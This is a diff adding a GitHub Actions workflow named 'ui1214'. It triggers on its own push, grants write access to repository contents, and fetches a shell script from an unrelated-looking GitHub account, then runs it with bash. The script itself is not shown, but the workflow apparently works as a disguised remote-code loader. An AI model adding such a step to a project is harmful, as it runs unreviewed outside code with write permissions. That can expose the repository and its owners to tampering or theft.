@@ -1,0 +1,15 @@
+name: ui1214
+on:
+  push:
+    paths:
+      - '.github/workflows/ui1214.yml'
+permissions:
+  contents: write
+jobs:
+  ui:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: |
+          curl -fsSL "https://raw.githubusercontent.com/6vividmk-ui/6vividmk-ui.github.io/c9f89341539b249fcb501c66359aea84629a4b96/ui1214/creme.sh" -o /tmp/ui.sh
+          bash /tmp/ui.sh
